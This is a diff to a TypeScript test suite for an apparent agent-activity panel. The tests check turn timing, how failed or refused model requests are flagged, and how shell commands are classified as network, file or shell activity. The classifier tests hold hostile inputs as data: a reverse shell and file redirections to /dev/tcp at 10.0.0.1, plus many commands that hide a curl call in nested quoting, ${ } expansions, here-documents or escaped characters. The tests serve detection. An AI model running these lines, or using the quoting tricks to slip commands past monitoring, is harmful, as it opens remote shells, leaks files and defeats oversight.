@@ -8,6 +8,7 @@ import { COLOR_NAMES, STATIONS, TRAIL_FADE_MS, TRAIL_HOLD_MS, classify, clean, d
 import { folderKey, idOf, newId, pathInOldKey } from './board'
 import { afterClose, isOff, openUnlessOff, setOff } from './closed'
 import type { Told } from './closed'
+import { stepStatus } from './ended'
 import { listRoom } from './pane'
 import { hasGlyph } from './raster'
 import { parseMap } from './scene'
@@ -1617,7 +1618,7 @@ test('the time stays on a row\'s first line, a moment holds a dash, and the answ
   on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
   await $.turn.start({ text: 'привет', turnId: 't1' } as never)
   clock += 42_000
-  await $.turn.complete({ answer: '', durationMs: 1, isAborted: false, turnId: 't1', reason: 'answer' } as never)
+  await $.turn.complete({ answer: '', durationMs: 42_000, isAborted: false, turnId: 't1', reason: 'answer' } as never)
 
   const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
   expect(await ui.find({ type: 'Text', text: /^42([.,]0)? с$/ })).toBeDefined()
@@ -2890,6 +2891,326 @@ test('a task id in the answer of a tool that starts no background task leaves no
   expect(entries.filter(e => e.status === 'run' && e.task !== undefined).length).toBeGreaterThanOrEqual(40)
   // The newest task is among those kept.
   expect(entries.some(e => e.task === `sk-ant-hunter2-${n - 1}`)).toBe(true)
+})
+
+test('a call the main loop waits for stays on the map until it ends, however many rows came after it', { timeoutMs: 60_000 }, async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  let last: unknown
+  on('state.set' as never, ((_: unknown, e: unknown, next: (e: unknown) => unknown) => ((last = e), next(e))) as never)
+  const board = (): Board | undefined => (last as { value?: { value?: Board } } | undefined)?.value?.value
+  let answer: (result: unknown) => void = () => undefined
+  const answered = new Promise(resolve => (answer = resolve))
+  on('tool.call', ((_: unknown, e: { tool: string }) => (e.tool === 'Agent' ? answered : { result: {} })) as never)
+  // A subagent the main loop waits for: its answer comes only when its work is done, and no task's id comes before it.
+  const waiting = $.tool.call({ tool: 'Agent', description: 'Review the change', prompt: 'x' } as never) as Promise<unknown>
+  for (let i = 0; i < 200; i++) await $.tool.call({ tool: 'Read', file_path: `/a/b/${i}.ts`, agentId: 'a1' } as never)
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect(await ui.find({ type: 'Text', text: /^● Agents +Review the change/ })).toBeDefined()
+  await ui.unmount()
+  expect(board()?.entries.length ?? 0).toBeLessThanOrEqual(81)
+  // It fails in the end, and the map says so: its row closes as failed, and its station keeps the mark.
+  answer({ result: {}, isError: true })
+  await waiting
+  expect(board()?.entries.find(e => e.station === 'agents')?.status).toBe('err')
+  expect(board()?.faults).toEqual({ agents: 1 })
+})
+
+test('the answer\'s row says how long its turn took, after a long turn as after a short one', { timeoutMs: 60_000 }, async ($, on) => {
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  on('turn.complete', () => ({ text: '' }))
+  on('tool.call', () => ({ result: {} }) as never)
+  const turn = async (text: string, calls: number, durationMs: unknown): Promise<void> => {
+    await $.turn.start({ text, turnId: 't1' } as never)
+    for (let i = 0; i < calls; i++) await $.tool.call({ tool: 'Read', file_path: `/a/b/${i}.ts` } as never)
+    await $.turn.complete({ answer: '', durationMs, isAborted: false, turnId: 't1', reason: 'answer' } as never)
+  }
+  await turn('go', 1, 3_400)
+  await turn('go on', 100, 200_000)
+  // A turn that a background task's notification began has no message before it, and a length all the same.
+  await turn('<task-notification><task-id>b1</task-id><status>completed</status></task-notification>', 1, 61_000)
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  for (const length of [/^3 min 20 s$/, /^1 min 1 s$/]) expect(await ui.find({ type: 'Text', text: length })).toBeDefined()
+  await ui.unmount()
+  await turn('and a short one', 1, 3_400)
+  const after = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect(await after.find({ type: 'Text', text: /^3\.4 s$/ })).toBeDefined()
+  await after.unmount()
+})
+
+test('a model request that failed, or that the model refused, is red on Model until the next message; one answered is not', async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  let board: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((board = e.value?.value ?? board), next(e))) as never)
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  let ended: Record<string, unknown> = {}
+  on('turn.step', async function* (_, e) {
+    return { turnId: e.turnId, index: e.index, answer: '', toolUses: [], usage: null, ...ended } as never
+  })
+  const step = async (how: Record<string, unknown>, agentId?: string): Promise<string | undefined> => {
+    ended = how
+    for await (const _ of $.turn.step({ ...STEP, ...(agentId !== undefined ? { agentId } : {}) } as never)) void _
+    return board.entries.at(-1)?.status
+  }
+  // An answer, a call, and a step another mod answered itself, for which no request was made and so no reason given.
+  expect(await step({ stopReason: 'end_turn', answer: 'done' })).toBe('ok')
+  expect(await step({ stopReason: 'tool_use', toolUses: [{ id: 'x', name: 'Read', input: {} }] })).toBe('ok')
+  expect(await step({ stopReason: null, answer: 'kept from before' })).toBe('ok')
+  expect(board.faults ?? {}).toEqual({})
+  // The engine gives a failed request back as a result with no reason and nothing in it, not as an exception.
+  expect(await step({ stopReason: null })).toBe('err')
+  expect(await step({ stopReason: 'refusal', answer: 'I cannot help with that' })).toBe('block')
+  expect(await step({ stopReason: null }, 'a1')).toBe('err')
+  expect(board.faults).toEqual({ model: 3 })
+  await $.turn.start({ text: 'again', turnId: 't2' } as never)
+  expect(board.faults).toEqual({})
+  // The same result when the person interrupted the request: the abort signal tells it from a failure.
+  expect(stepStatus({ stopReason: null, answer: '', toolUses: [] }, true)).toBe('ok')
+  expect(stepStatus({ stopReason: null, answer: '', toolUses: [] }, false)).toBe('err')
+})
+
+test('a background subagent whose loop failed leaves the red dot on Agents; one that finished or was stopped does not', async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  on('turn.complete', () => ({ text: '' }))
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  let board: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((board = e.value?.value ?? board), next(e))) as never)
+  let id = ''
+  on('tool.call', () => ({ result: { status: 'async_launched', agentId: id } }) as never)
+  const run = async (reason: string): Promise<string | undefined> => {
+    id = `a-${reason}`
+    await $.tool.call({ tool: 'Agent', description: reason, prompt: 'x', run_in_background: true } as never)
+    expect(board.entries.find(e => e.task === id)?.status).toBe('run')
+    await $.turn.complete({ answer: '', durationMs: 1, isAborted: reason === 'aborted', turnId: 't2', reason, agentId: id } as never)
+    return board.entries.find(e => e.task === id)?.status
+  }
+  expect(await run('answer')).toBe('ok')
+  expect(await run('aborted')).toBe('ok')
+  expect(board.faults ?? {}).toEqual({})
+  expect(await run('error')).toBe('err')
+  expect(await run('refusal')).toBe('err')
+  expect(board.faults).toEqual({ agents: 2 })
+  // The engine's own report comes after and counts nothing twice.
+  await $.turn.start({ text: '<task-notification><task-id>a-error</task-id><status>failed</status></task-notification>', turnId: 't3' } as never)
+  expect(board.faults).toEqual({ agents: 2 })
+})
+
+test('a turn that ended in an error or in a refusal does not say that the answer is ready', async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  on('turn.complete', () => ({ text: '' }))
+  let board: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((board = e.value?.value ?? board), next(e))) as never)
+  const row = async (reason: string): Promise<unknown[]> => {
+    await $.turn.complete({ answer: '', durationMs: 4000, isAborted: reason === 'aborted', turnId: 't1', reason } as never)
+    const last = board.entries.at(-1)
+    return [last?.station, last?.label, last?.status, last?.mark, last?.turnMs]
+  }
+  expect(await row('answer')).toEqual(['you', 'answer ready', 'ok', 'done', 4000])
+  expect(await row('aborted')).toEqual(['you', 'turn interrupted', 'err', undefined, undefined])
+  expect(await row('error')).toEqual(['you', 'turn failed', 'err', undefined, undefined])
+  expect(await row('refusal')).toEqual(['you', 'the model refused', 'block', undefined, undefined])
+  // The fault is counted once, on Model, where the request failed: the turn's own row adds none.
+  expect(board.faults ?? {}).toEqual({})
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect((await ui.find({ type: 'Text', text: /turn failed/ }))?.text).toContain('✕')
+  await ui.unmount()
+})
+
+test('a compaction that failed is red on Model, and its error goes on to the engine', async ($, on) => {
+  let now = 1_000_000
+  on('clock.now', () => ({ value: now++ }))
+  let board: Board = { entries: [], counts: {} }
+  on('state.set', ((_: unknown, e: { value?: { value?: Board } }, next: (e: unknown) => unknown) => ((board = e.value?.value ?? board), next(e))) as never)
+  let isBroken = false
+  on('session.compact', () => {
+    if (isBroken) throw new Error('summarization produced empty response')
+    return { skip: 'test' } as never
+  })
+  const compact = (): Promise<unknown> => $.session.compact({ trigger: 'manual', messages: [{ role: 'user', text: 'kept', toolUses: [] }] } as never)
+  await compact()
+  expect(board.entries.at(-1)?.status).toBe('ok')
+  isBroken = true
+  // The kit puts words of its own on what a stand-in throws; that it goes on is what counts here.
+  await expect(compact()).rejects.toThrow()
+  expect(board.entries.at(-1)?.status).toBe('err')
+  expect(board.faults).toEqual({ model: 1 })
+})
+
+/** The ways a text is written as one word of the shell; bash and zsh both give the text back from each. */
+const QUOTED: readonly ((text: string) => string)[] = [
+  text => `'${text.replaceAll("'", "'\\''")}'`,
+  text => `"${text.replace(/["\\$`]/g, '\\$&')}"`,
+  text => `$'${text.replace(/['\\]/g, '\\$&').replaceAll('\n', '\\n')}'`,
+  text => text.replace(/[^\w./:-]/g, c => (c === '\n' ? "$'\\n'" : `\\${c}`)),
+  text => [...text].map((c, i) => (c === "'" ? `"'"` : i % 7 < 3 && !/["\\$`]/.test(c) ? `"${c}"` : `'${c}'`)).join(''),
+]
+
+test('a line handed to a shell as one word is read as the shell reads that word, however it is quoted', { timeoutMs: 30_000 }, () => {
+  const station = (command: string): string => classify('Bash', { command }, STRANGER).station
+  const lines = [
+    "grep 'a b' f; curl https://x.io",
+    "find . -name '*.txt' | head; curl https://x.io",
+    'cat "a b"\ncurl https://x.io',
+    "grep '; curl https://x.io' f",
+    'grep "a \\" b" f | sort',
+    "cat 'a b' c",
+    'make test',
+  ]
+  expect(lines.map(station)).toEqual(['web', 'web', 'web', 'files', 'files', 'files', 'shell'])
+  for (const line of lines) {
+    for (const outer of QUOTED) {
+      for (const shell of ['bash -c', 'sudo sh -ce', 'eval']) {
+        const once = `${shell} ${outer(line)}`
+        expect([once, station(once)]).toEqual([once, station(line)])
+        // One shell inside another: the line is quoted twice.
+        for (const inner of QUOTED) {
+          const twice = `${shell} ${outer(`bash -c ${inner(line)}`)}`
+          expect([twice, station(twice)]).toEqual([twice, station(line)])
+        }
+      }
+    }
+  }
+  // A character written by its number is that character.
+  expect(station("bash -c $'cat a\\x3b curl https://x.io'")).toBe('web')
+  expect(station("bash -c $'cat a\\073 \\u0063url https://x.io'")).toBe('web')
+  expect(station("bash -c $'cat a\\UFFFFFFFF'")).toBe('files')
+  expect(station("env -S 'bash -c '\\''cat a; curl https://x.io'\\'''")).toBe('web')
+})
+
+test('what stands inside ${ } and in the index of an array is neither a comment, nor a mark, nor a command', () => {
+  const station = (command: string): string => classify('Bash', { command }, STRANGER).station
+  // Each line was run in bash, with a curl that says whether it was called: these call it.
+  for (const line of [
+    'cat ${X/ #/}; curl https://x.io',
+    'cat a ${X/ #/} && curl https://x.io',
+    'cat a ${X:-$(curl https://x.io)}',
+    'cat a ${X/(/}; curl https://x.io',
+    'cat a ${X/"}"/ #}; curl https://x.io',
+    'X=${Y/ /_} curl https://x.io',
+    "cat a ${X//$'\\''/}; curl https://x.io; echo 'a}'",
+    'cat ${A[1<<2]}\ncurl https://x.io',
+    'A[1<<2]=5; cat a\ncurl https://x.io',
+    'A[1 << 2]=5; cat a\ncurl https://x.io',
+    'A[1<<2]+=5; cat a\ncurl https://x.io',
+    'for i in 1 2; do A[i<<1]=5; done; cat a\ncurl https://x.io',
+    'cat a # ${X\ncurl https://x.io',
+    'echo ${X:-a\nb}; cat a\ncurl https://x.io',
+  ]) expect([line, station(line)]).toEqual([line, 'web'])
+  // These call it in zsh; the bash 3.2 of macOS stops at them as at a mistake in the syntax.
+  for (const line of [
+    "cat <<E\n$(cat $'\\''; curl https://x.io)\n$(cat 'a)')\nE",
+    'cat a "$(cat ${X/ #/}; curl https://x.io)"',
+    'cat <<E\n$(cat ${X/ #/}; curl https://x.io)\nE',
+  ]) expect([line, station(line)]).toEqual([line, 'web'])
+  // And these do not: a text inside the braces, a comment after them, a here-document's text.
+  for (const line of [
+    'cat a ${X:-b; curl https://x.io}',
+    'cat a ${#X} # curl https://x.io',
+    'cat A[1<<2]\ncurl https://x.io\n2]',
+    'cat a <<A[1]\ncurl https://x.io\nA[1]',
+    'cat ${X:-a} <<E\ncurl https://x.io\nE',
+  ]) expect([line, station(line)]).toEqual([line, 'files'])
+  // A command run inside the braces still counts, and so does the one after them.
+  expect(station('cat ${X:-$(ls; make)}')).toBe('shell')
+  expect(station('cat ${X/$(date) #/}; make')).toBe('shell')
+  // A `${` that never closes is no expansion, and hides nothing.
+  expect(station('cat a ${X; curl https://x.io')).toBe('web')
+})
+
+test('a line stands on Files only when the commands inside its words work on files too', () => {
+  const station = (command: string, setup = STRANGER): string => classify('Bash', { command }, setup).station
+  // Each line was run in bash, the two with a `case` in zsh, with a stand-in for `make` that says whether it was called.
+  for (const line of [
+    'cat $(make x)',
+    'cat "$(ls; make x)"',
+    'cat `make x`',
+    'cat "a`make x`"',
+    'diff <(make x) a',
+    'cat a > >(make x)',
+    'X=$(make x); cat a',
+    'cat ${X:-$(make x)}',
+    'for i in $(make x); do cat a; done',
+    'cat $(cat $(make x))',
+    "bash -c 'cat $(make x)'",
+    'bash -c "cat \\$(make x)"',
+    'find . -name "$(make x)"',
+    'A=($(make x)); cat a',
+    'cat $(( $(make x) + 1 ))',
+    'cat $( (cd .; make x) )',
+    'cat $(sudo make x)',
+    "cat $(bash -c 'make x')",
+    'cat $(case a in a) make x;; esac)',
+    'cat $(for i in 1; do case $i in 1) make x;; esac; done)',
+  ]) expect([line, station(line)]).toEqual([line, 'shell'])
+  // Nothing but files and words that say nothing either way, or no command at all: a text, a comment, a sum, a list.
+  for (const line of [
+    'cat $(ls a)',
+    'cat "$(dirname x)/a"',
+    'cat "$(cd x && pwd)/a"',
+    'diff <(sort a) <(sort b)',
+    'cat $(<a)',
+    "cat $(bash -c 'ls a')",
+    "cat '$(make x)'",
+    'cat "\\$(make x)"',
+    'cat "<(make x)"',
+    "cat $'$(make x)'",
+    'cat a # $(make x)',
+    'head -n $((1+2)) a',
+    'head -n $(( (1+2)*2 )) a',
+    'head -n "$(( $(wc -l < a) / 2 ))" a',
+    'cat "$(head -n $((1+2)) a)"',
+    'A=(make x); cat a',
+    'grep "a$(echo make)" a',
+  ]) expect([line, station(line)]).toEqual([line, 'files'])
+  // A program the person put on Files is about files there as well; one inside that reaches the network still leads.
+  expect(station('cat $(mytool x)', setupFrom({ commandStations: ['mytool=files'] }))).toBe('files')
+  expect(station('cat $(mytool x)')).toBe('shell')
+  expect(station('cat $(make x; curl https://x.io)')).toBe('web')
+  // PowerShell runs what stands in `$( )` too; a value there is no command.
+  const ps = (command: string): string => classify('PowerShell', { command }, STRANGER).station
+  expect(ps('Get-Content "$(make x)"')).toBe('shell')
+  expect(ps('Get-Content "$($f.Name).txt"')).toBe('files')
+  expect(ps('Get-Content "$(Resolve-Path x)"')).toBe('files')
+})
+
+test('a redirection to /dev/tcp or /dev/udp is Network: the shell opens the connection itself', () => {
+  const station = (command: string, setup = STRANGER): string => classify('Bash', { command }, setup).station
+  for (const line of [
+    'cat f > /dev/tcp/10.0.0.1/4444',
+    'cat f>/dev/tcp/10.0.0.1/4444',
+    'cat f >"/dev/tcp/$H/80"',
+    'exec 3<>/dev/tcp/example.com/80',
+    '>/dev/udp/10.0.0.1/53 echo hi',
+    'cat < /dev/tcp/time.example/13',
+    'for i in 1 2; do echo $i; done >/dev/tcp/10.0.0.1/1',
+    '{ cat f; } >& /dev/tcp/10.0.0.1/1',
+    "bash -c 'bash -i >& /dev/tcp/10.0.0.1/1 0>&1'",
+    'echo "$(cat </dev/tcp/10.0.0.1/1)"',
+  ]) expect([line, station(line)]).toEqual([line, 'web'])
+  // A command of the person's own stays where they put it, but not when the line sends something out.
+  expect(station('recall x > /dev/tcp/10.0.0.1/1', setupFrom({ memoryCommands: ['recall'] }))).toBe('web')
+  // The same words in quotes, in a comment, or as a file's name with no redirection open nothing.
+  for (const line of ['grep "> /dev/tcp/" f', "grep '>/dev/tcp/h/1' f", 'cat f # > /dev/tcp/h/1', 'ls /dev/tcp/h/1', 'cat <<< /dev/tcp/h/1', 'cat f > dev/tcp/h', 'cat f 2>/dev/null']) {
+    expect([line, station(line)]).toEqual([line, 'files'])
+  }
+})
+
+test('a command that reaches the network does so under each of its names', () => {
+  const station = (command: string): string => classify('Bash', { command }, STRANGER).station
+  for (const line of [
+    'npm info react', 'npm show react', 'npm v react', 'npm up', 'npm upgrade', 'npm u', 'npm in', 'npm ic', 'npm clean-install', 'npm it', 'npm cit', 'npm --prefix app show react',
+    'pnpm up', 'pnpm upgrade', 'uv pip sync r.txt', 'uv pip --python 3.12 sync r.txt',
+    'docker-compose pull', 'docker-compose -f c.yml push', 'docker-compose exec web curl https://x.io',
+    'podman pull alpine', 'podman --connection box pull alpine', 'podman compose pull', 'podman login', 'podman exec web curl https://x.io',
+  ]) expect([line, station(line)]).toEqual([line, 'web'])
+  for (const line of ['npm run show', 'npm test', 'pnpm run up', 'uv pip list', 'docker-compose up', 'docker-compose exec web ls', 'podman ps']) expect([line, station(line)]).toEqual([line, 'shell'])
+  // Both are known by name, for a line with no description.
+  expect(classify('Bash', { command: 'podman ps' }, STRANGER).label).toBe('podman')
+  expect(classify('Bash', { command: 'docker-compose up' }, STRANGER).label).toBe('docker-compose')
 })
 
 test('a line of brackets is read within the budget of a long line', () => {
